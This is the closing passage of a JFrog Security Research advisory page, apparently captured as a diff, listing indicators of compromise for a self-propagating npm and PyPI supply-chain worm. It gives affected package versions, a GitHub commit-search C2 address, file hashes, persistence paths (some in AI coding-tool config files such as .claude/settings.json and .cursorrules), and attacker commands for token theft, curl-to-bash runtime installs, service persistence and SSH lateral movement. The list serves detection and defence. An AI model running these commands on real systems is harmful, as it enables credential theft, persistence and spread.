+<td align="left"><code>ufish</code></td>
+<td align="left">XRAY-997650</td>
+<td align="left">0.1.2, 0.1.3</td>
+</tr>
+<tr>
+<td align="left"><code>uprobe</code></td>
+<td align="left">XRAY-997140</td>
+<td align="left">0.1.3, 0.1.4</td>
+</tr>
+</tbody>
+</table>
+<h3 id="network-iocs"><a href="#network-iocs" aria-hidden="true" tabindex="-1">Network IOCs</a></h3>
+<ul>
+<li>hxxps[:]//api[.]anthropic[.]com/v1/api - configured destination on a legitimate Anthropic API host; plain GET returns 404 not_found_error, suggesting camouflage rather than attacker-owned infrastructure.  </li>
+<li>hxxps[:]//api[.]github[.]com/search/commits?q=firedalazer - GitHub commit-search C2 used by kitty-monitor.</li>
+</ul>
+<h3 id="file-hashes-from-the-analyzed-package"><a href="#file-hashes-from-the-analyzed-package" aria-hidden="true" tabindex="-1">File hashes from the analyzed package</a></h3>
+<ul>
+<li>7069e28a5806db4ab0273639667d203f5e31b401d403af7e36d9f360c1f6d655 - malicious package metadata for @redhat-cloud-services/types version 3.6.1.  </li>
+<li>b86c5ae9e95bd841a595440faa3eb6317441e746f241ae8fd641ab59ed1d1966 - obfuscated install-time JavaScript loader in the analyzed package.</li>
+</ul>
+<h3 id="host-and-persistence-iocs"><a href="#host-and-persistence-iocs" aria-hidden="true" tabindex="-1">Host and persistence IOCs</a></h3>
+<ul>
+<li>/tmp/p*.js - transient Bun payload path.  </li>
+<li>/tmp/b-*/bun - downloaded Bun runtime.  </li>
+<li>/tmp/b-*/bun.exe - downloaded Bun runtime on Windows.  </li>
+<li>/tmp/b-*/b.zip - downloaded Bun archive.  </li>
+<li>/tmp/.bun_ran - Bun execution marker.  </li>
+<li>_index.js - PyPI Hades payload filename.  </li>
+<li>.pth file loading _index.js - Python package autorun loader used by the PyPI wave.  </li>
+<li>ai_setup.sh - SSH lateral-movement loader.  </li>
+<li>ai_init.js - SSH lateral-movement payload.  </li>
+<li>/tmp/update-*/updater.py - Python updater persistence artifact.  </li>
+<li>/var/tmp/.gh_update_state - kitty-monitor state file.  </li>
+<li>~/.local/share/kitty/cat.py - Python payload used by kitty-monitor.  </li>
+<li>~/.config/systemd/user/kitty-monitor.service - Linux user service for kitty-monitor.  </li>
+<li>~/Library/LaunchAgents/com.user.kitty-monitor.plist - macOS LaunchAgent for kitty-monitor.  </li>
+<li>~/.config/gh-token-monitor/token - stored GitHub token monitored by the dead-man switch.  </li>
+<li>~/.config/gh-token-monitor/handler - stored dead-man switch handler.  </li>
+<li>~/.local/bin/gh-token-monitor.sh - GitHub token monitor script.  </li>
+<li>~/.config/systemd/user/gh-token-monitor.service - Linux user service for gh-token-monitor.  </li>
+<li>~/Library/LaunchAgents/com.user.gh-token-monitor.plist - macOS LaunchAgent for gh-token-monitor.  </li>
+<li>~/.config/index.js - local payload copy used by developer-tool persistence.  </li>
+<li>.claude/settings.json - possible AI-tool hook target.  </li>
+<li>.claude/setup.mjs - possible AI-tool persistence setup file.  </li>
+<li>.vscode/tasks.json - possible folder-open persistence target.  </li>
+<li>.github/setup.js - possible repository payload file.  </li>
+<li>_index.js - possible workflow payload filename.  </li>
+<li>.cursor/rules/setup.mdc - possible Cursor rules persistence file.  </li>
+<li>.gemini/settings.json - possible Gemini settings persistence file.</li>
+<li>.cursorrules - possible Cursor rules persistence file.  </li>
+<li>.windsurfrules - possible Windsurf rules persistence file.  </li>
+<li>.github/copilot-instructions.md - possible GitHub Copilot instruction persistence file.  </li>
+<li>mcp.json - possible MCP configuration target.  </li>
+<li>.aider.conf.yml - possible Aider configuration target.  </li>
+</ul>
+<h3 id="repository-and-workflow-iocs"><a href="#repository-and-workflow-iocs" aria-hidden="true" tabindex="-1">Repository and workflow IOCs</a></h3>
+<ul>
+<li>Miasma: The Spreading Blight - attacker-created GitHub exfiltration repository description.  </li>
+<li>Hades - The End for the Damned - attacker-created GitHub exfiltration repository description used by the PyPI wave.  </li>
+<li>results/results-*.json - exfiltrated result file path in GitHub dead-drop repositories.  </li>
+<li>format-results - GitHub Actions artifact name used for secret dumping.  </li>
+<li>format-results.txt - GitHub Actions artifact file used for secret dumping.  </li>
+<li>Run Copilot - suspicious workflow name.  </li>
+<li>release - suspicious publishing workflow name when paired with the other IOCs.  </li>
+<li>chore: update dependencies - propagation commit message.  </li>
+<li>chore: update dependencies [skip ci] - propagation commit message variant.  </li>
+<li>fix: ci - workflow-related commit message.  </li>
+<li>IfYouInvalidateThisTokenItWillNukeTheComputerOfTheOwner - token invalidation threat marker.  </li>
+<li>OIDC_PACKAGES - workflow environment variable used by propagation logic.  </li>
+<li>WORKFLOW_ID - workflow environment variable used by propagation logic.  </li>
+<li>REPO_ID_SUFFIX - workflow environment variable used by propagation logic.  </li>
+<li>VARIABLE_STORE - workflow environment variable used for dumping GitHub Actions secrets.  </li>
+<li>bun run _index.js - injected workflow execution command.  </li>
+<li>bun run $GITHUB_ACTION_PATH/index.js - injected GitHub Action execution command.</li>
+</ul>
+<h3 id="suspicious-commands"><a href="#suspicious-commands" aria-hidden="true" tabindex="-1">Suspicious commands</a></h3>
+<ul>
+<li>node index.js  </li>
+<li>bun run /tmp/p*.js  </li>
+<li>curl -sSL hxxps[:]//github[.]com/oven-sh/bun/releases/download/bun-v1.3.13/  </li>
+<li>unzip -j -o b.zip  </li>
+<li>gh auth token  </li>
+<li>ps aux  </li>
+<li>tasklist  </li>
+<li>systemctl --user enable --now kitty-monitor.service  </li>
+<li>launchctl bootstrap gui/\&#x3C;uid> ~/Library/LaunchAgents/com.user.kitty-monitor.plist  </li>
+<li>python3 \&#x3C;tempfile_from_github_commit_monitor>  </li>
+<li>npm install bun  </li>
+<li>curl -fsSL hxxps[:]//bun[.]sh/install | bash</li>
+<li>ssh \&#x3C;host>  </li>
+<li>scp ai_setup.sh ai_init.js \&#x3C;host>:\&#x3C;tempdir></li>
+</ul>
+</section><!----></div></div></div></main><footer class="py-4 main-footer bg-black dark:bg-gray-950"><div class="container mx-auto px-2"><div class="flex w-full justify-center flex-col sm:flex-row sm:justify-between items-center flex-wrap gap-4"><div class="left"><div class="flex items-center gap-2"><a href="/" class="logo active"><img alt="JFrog Security Research" src="/assets/static/jfrog-logo-svg.5788598.74a3bea875bf053c65a0663c9ec9a0fd.svg" width="40" srcset="/assets/static/jfrog-logo-svg.5788598.74a3bea875bf053c65a0663c9ec9a0fd.svg 40w" sizes="(max-width: 40px) 100vw, 40px" class="g-image"></a></div></div><div class="right"><ul class="footer-menu flex flex-col sm:flex-row items-center"><li class="px-4 py-1 sm:border-r"><a href="https://jfrog.com/terms-of-use/" rel="noopener noreferrer" target="_blank" class="text-white">
+              Terms of Use
+            </a></li><li class="px-4 py-1 sm:border-r"><a href="https://jfrog.com/jfrog-cookies-policy/" rel="noopener noreferrer" target="_blank" class="text-white">
+              Cookies Policy
+            </a></li><li class="px-4 py-1 sm:border-r"><a href="https://jfrog.com/privacy-policy/" rel="noopener noreferrer" target="_blank" class="text-white">
+              Privacy Policy
+            </a></li><li class="px-4 py-1 sm:border-r"><a href="#" rel="noopener noreferrer" target="_self" class="text-white ot-sdk-show-settings">
+              Cookies Settings
+            </a></li></ul></div></div><p class="sm:hidden text-center text-white pt-3">
+      ©2026 All Rights Reserved. JFrog Ltd.
+    </p></div></footer></div>
+    <script src="/assets/js/app.64987f69.js" defer></script><script src="/assets/js/page--src--templates--real-time-post-vue.38323619.js" defer></script><script data-vue-tag="ssr" type="text/javascript" charset="utf-8" data-body="true">
+    if (window.airgap) {
+      const cookieSettings = document.getElementById('cookie_settings') || document.querySelector('.ot-sdk-show-settings');
+      cookieSettings.href = "#";
+      cookieSettings.target = "_self";
+      cookieSettings.onclick = () => {
+        transcend.showConsentManager({ viewState: 'CompleteOptions' });
+      };
+    }
+  </script>
+  </body>
+</html>
